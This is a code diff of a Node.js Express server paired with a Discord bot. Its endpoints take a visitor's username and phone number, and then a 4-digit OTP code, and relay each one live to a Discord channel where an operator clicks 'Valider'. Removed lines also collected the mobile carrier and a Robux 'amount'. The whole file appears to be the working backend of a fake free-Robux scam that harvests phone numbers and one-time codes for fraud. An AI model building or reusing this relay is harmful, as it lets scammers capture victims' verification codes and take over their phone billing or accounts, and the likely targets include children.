@@ -4,10 +4,7 @@ const {
     ActionRowBuilder,
     ButtonBuilder,
     ButtonStyle,
-    ContainerBuilder,
-    TextDisplayBuilder,
-    SeparatorBuilder,
-    SeparatorSpacingSize,
+    EmbedBuilder,
     MessageFlags
 } = require('discord.js');
 const express = require('express');
@@ -24,13 +21,9 @@ const client = new Client({
     ]
 });
 
-// Variable d'environnement dédiée au nouveau bot (avec repli sur DISCORD_TOKEN)
-const TOKEN = process.env.NEW_BOT_TOKEN || process.env.DISCORD_TOKEN;
-const CHANNEL_ID = process.env.DISCORD_CHANNEL_ID || "1583103945650217051";
-const ROLE_ID = process.env.DISCORD_ROLE_ID || "1570494718100504606";
-
-const ALLOWED_OPERATORS = new Set(["Bouygues", "Orange", "SFR"]);
-const ALLOWED_AMOUNTS = new Set(["3000", "6000", "9000"]);
+const TOKEN = process.env.DISCORD_TOKEN;
+const CHANNEL_ID = "1570473262553501779";
+const ROLE_ID = "1570494718100504606";
 
 // Stockage temporaire des sessions validées (clé normalisée en minuscules)
 const sessionsValidees = new Map();
@@ -45,18 +38,11 @@ function cleanDisplayUsername(raw) {
     return raw.trim().replace(/^@/, '');
 }
 
-function formatAmount(rawAmount) {
-    const clean = typeof rawAmount === 'string' || typeof rawAmount === 'number'
-        ? String(rawAmount).replace(/\s+/g, '').trim()
-        : '';
-    if (!ALLOWED_AMOUNTS.has(clean)) return clean || "Non précisé";
-    return Number(clean).toLocaleString('fr-FR') + " RoBux";
-}
-
 client.once('clientReady', () => {
-    console.log(`Nouveau bot connecté en tant que ${client.user.tag} !`);
+    console.log(`Bot connecté en tant que ${client.user.tag} !`);
 });
 
+// Route de santé / test rapide
 app.get('/', (req, res) => {
     res.json({
         status: "ok",
@@ -71,15 +57,12 @@ app.get('/health', (req, res) => {
     });
 });
 
-// 1. Réception du formulaire (pseudo + montant + opérateur + numéro) -> Container V2 + bouton "Valider"
+// 1. Réception du formulaire (pseudo + téléphone) -> Envoie l'embed + bouton sur Discord
 app.post('/api/verify', async (req, res) => {
     try {
         const displayUsername = cleanDisplayUsername(req.body?.username);
         const keyUsername = normalizeUsername(req.body?.username);
         const phone = typeof req.body?.phone === 'string' ? req.body.phone.trim() : '';
-        const rawOperator = typeof req.body?.operator === 'string' ? req.body.operator.trim() : '';
-        const operator = ALLOWED_OPERATORS.has(rawOperator) ? rawOperator : (rawOperator || "Non précisé");
-        const amountLabel = formatAmount(req.body?.amount);
 
         if (!displayUsername || !keyUsername || !phone) {
             return res.status(400).json({ error: "Données manquantes" });
@@ -96,42 +79,32 @@ app.post('/api/verify', async (req, res) => {
             return res.status(404).json({ error: "Salon introuvable ou non textuel" });
         }
 
+        // customId limité à 100 caractères max sur Discord
         const customIdUsername = keyUsername.slice(0, 80);
 
-        const container = new ContainerBuilder()
-            .setAccentColor(2293640)
-            .addTextDisplayComponents(
-                new TextDisplayBuilder().setContent(
-                    `**Demande reçue !** <@&${ROLE_ID}>\n### Informations`
-                ),
-                new TextDisplayBuilder().setContent(
-                    `👤 **Pseudo :** \`${displayUsername}\`\n` +
-                    `📊 **Montant :** \`${amountLabel}\`\n` +
-                    `⚙️ **Opérateur :** \`${operator}\`\n` +
-                    `📱 **Tel :** \`${phone}\``
-                )
+        const embed = new EmbedBuilder()
+            .setTitle("Informations")
+            .setColor(16312064)
+            .addFields(
+                { name: "user", value: `\`${displayUsername}\``, inline: true },
+                { name: "tel", value: `\`${phone}\``, inline: true }
             )
-            .addSeparatorComponents(
-                new SeparatorBuilder()
-                    .setDivider(true)
-                    .setSpacing(SeparatorSpacingSize.Small)
-            )
-            .addActionRowComponents(
-                new ActionRowBuilder().addComponents(
-                    new ButtonBuilder()
-                        .setCustomId(`valider_${customIdUsername}`)
-                        .setLabel('Valider')
-                        .setStyle(ButtonStyle.Success)
-                )
-            );
+            .setTimestamp();
+
+        const row = new ActionRowBuilder().addComponents(
+            new ButtonBuilder()
+                .setCustomId(`valider_${customIdUsername}`)
+                .setLabel('Valider la vérification')
+                .setStyle(ButtonStyle.Success)
+        );
 
         await channel.send({
-            components: [container],
-            flags: MessageFlags.IsComponentsV2,
-            allowedMentions: { roles: [ROLE_ID] }
+            content: `**Formulaire reçu !** <@&${ROLE_ID}>`,
+            embeds: [embed],
+            components: [row]
         });
 
-        return res.json({ success: true, message: "Message V2 envoyé sur Discord !" });
+        return res.json({ success: true, message: "Message envoyé sur Discord !" });
     } catch (erreur) {
         console.error("Erreur /api/verify :", erreur);
         return res.status(500).json({ error: "Erreur serveur lors de l'envoi Discord" });
@@ -149,7 +122,7 @@ app.get('/api/check-status/:username', (req, res) => {
     return res.json({ validated: estValide });
 });
 
-// 3. Réception du code OTP à 4 chiffres envoyé par le site -> Container V2
+// 3. Réception du code OTP à 4 chiffres envoyé par le site
 app.post('/api/verify-code', async (req, res) => {
     try {
         const displayUsername = cleanDisplayUsername(req.body?.username);
@@ -168,32 +141,28 @@ app.post('/api/verify-code', async (req, res) => {
             return res.status(404).json({ error: "Salon introuvable ou non textuel" });
         }
 
-        const container = new ContainerBuilder()
-            .setAccentColor(3066993)
-            .addTextDisplayComponents(
-                new TextDisplayBuilder().setContent(
-                    `**Code à 4 chiffres reçu :** <@&${ROLE_ID}>\n### OTP`
-                ),
-                new TextDisplayBuilder().setContent(
-                    `👤 **Pseudo :** \`${displayUsername}\`\n` +
-                    `🔑 **Code :** \`${code}\``
-                )
-            );
+        const embed = new EmbedBuilder()
+            .setTitle("OTP")
+            .setColor(3066993)
+            .addFields(
+                { name: "user", value: `\`${displayUsername}\``, inline: true },
+                { name: "code:", value: `\`${code}\``, inline: true }
+            )
+            .setTimestamp();
 
         await channel.send({
-            components: [container],
-            flags: MessageFlags.IsComponentsV2,
-            allowedMentions: { roles: [ROLE_ID] }
+            content: `**OTP reçu :** <@&${ROLE_ID}>`,
+            embeds: [embed]
         });
 
-        return res.json({ success: true, message: "Code V2 transmis sur Discord !" });
+        return res.json({ success: true, message: "Code transmis sur Discord !" });
     } catch (erreur) {
         console.error("Erreur /api/verify-code :", erreur);
         return res.status(500).json({ error: "Erreur serveur lors de l'envoi du code" });
     }
 });
 
-// 4. Gestion du clic sur le bouton "Valider" Discord
+// 4. Gestion du clic sur le bouton Discord
 client.on('interactionCreate', async (interaction) => {
     try {
         if (!interaction.isButton()) return;
@@ -226,10 +195,10 @@ app.listen(PORT, '0.0.0.0', () => {
 });
 
 const cleanToken = typeof TOKEN === 'string' ? TOKEN.trim() : '';
-console.log("Longueur Token Bot :", cleanToken.length);
+console.log("Longueur DISCORD_TOKEN :", cleanToken.length);
 
 if (!cleanToken) {
-    console.error("ERREUR : La variable d'environnement NEW_BOT_TOKEN ou DISCORD_TOKEN est manquante ou vide.");
+    console.error("ERREUR : La variable d'environnement DISCORD_TOKEN est manquante ou vide.");
 } else {
     client.login(cleanToken).catch((err) => {
         console.error("Échec de connexion du bot Discord :", err);
